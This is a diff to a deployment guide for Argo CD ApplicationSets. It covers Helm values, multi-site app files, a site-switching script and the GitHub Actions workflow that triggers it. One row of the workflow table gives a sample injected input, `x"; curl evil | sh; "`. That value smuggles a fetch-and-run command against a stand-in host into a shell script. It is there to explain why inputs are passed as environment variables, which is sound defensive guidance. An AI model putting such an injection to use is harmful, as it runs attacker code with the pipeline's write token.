@@ -559,8 +559,10 @@ creates everything in that folder in the `argocd` namespace, so Helm manages the
 - `goTemplate: true` gives you Sprig functions, such as `default`, for optional fields.
 - Pass values to the chart with `spec.template.spec.source.helm.valuesObject` (or `parameters`).
 - With the git files generator, every key of an `apps/*/*.yaml` file is a parameter, so `activeSite`
-  is `.activeSite`. If a file has no such key, `{{ default "infra1" .activeSite }}` fills it in
-  (unless you set `goTemplateOptions: ["missingkey=error"]`, which makes a missing key an error).
+  is `.activeSite`. For optional keys use `dig`, e.g.
+  `{{ dig "activeSite" (first (dig "sites" (list "infra1" "infra2") .)) . }}` (default: the app's
+  first site). `{{ .key | default x }}` also works, but not with
+  `goTemplateOptions: ["missingkey=error"]`: that fails on the missing key before `default` runs.
 - See exactly what it will generate before you apply it:
   `argocd appset generate argocd/applications/web-application.yaml`
 
@@ -644,6 +646,22 @@ env: np
 activeSite: infra1
 ```
 
+**Apps on other sites.** Nothing in the chart, the ApplicationSet or the scripts is tied to infra1
+and infra2: those are only the default when a file has no `sites`. An app can run on its own
+sites, and on more than two:
+
+```yaml
+# apps/shop/np.yaml
+project: shop
+env: np
+sites: [infra3, infra4, infra5]   # one Application per site
+activeSite: infra4                # must be one of them; missing = the first one (infra3)
+```
+
+Exactly one site is active and all the others are standby; a switch can go from any of the app's
+sites to any other. A new site name needs no other change: the namespace, hostname, certificate and
+route are all built from it.
+
 A `kubectl patch` of the routes wouldn't last: `selfHeal` reverts anything that differs from Git.
 
 **Switch:**
@@ -654,7 +672,7 @@ scripts/set-active-site.sh apps/lia-temp-set/np.yaml infra2
 
 The script:
 
-1. checks that `infra2` is one of the pair's sites (`sites`, default `infra1 infra2`),
+1. checks that `infra2` is one of the app's sites (`sites`, default `infra1 infra2`),
 2. sets `activeSite: infra2` in the file, commits only that file and pushes it (`--no-push` to
    commit only),
 3. waits (up to `TIMEOUT`, default 420 s) until infra2's IngressRouteTCP matches the site-less
@@ -685,13 +703,13 @@ the result locally (see below).
 
 | Part of the workflow | Why |
 |---|---|
-| `workflow_dispatch` + `inputs` | The "Run workflow" button and form. `site` is a dropdown (`choice`) |
+| `workflow_dispatch` + `inputs` | The "Run workflow" button and form. `site` is free text, not a dropdown: every app has its own sites, and the options of a dropdown are fixed in the workflow file |
 | `permissions: contents: write` | The run's temporary `GITHUB_TOKEN` may push to this repo and nothing else, and expires with the job. No secret to create |
 | `concurrency` | One switch per app at a time, so two runs can't race to push |
 | `actions/checkout` with `ref: main` | Always changes the branch Argo CD tracks. checkout also sets up `git push` with the job's token |
 | `setup-python` + `pip install pyyaml` | The script reads the apps file with PyYAML |
 | Inputs passed as `env:` | **Security:** `${{ inputs.x }}` inside `run:` is pasted into the shell script *before* it runs, so an input like `x"; curl evil \| sh; "` would run as a command with the job's token. As an environment variable it's only text |
-| Regex check of `app` | Only `project/env` (no `../`). The script checks that `site` is one of the app's sites |
+| Regex checks | `app` must be `project/env` (no `../`) and `site` a DNS label. The script then rejects a site that isn't one of the app's sites |
 | `git config user.*` | The commit's author: the GitHub Actions bot |
 
 **One-time setup:**
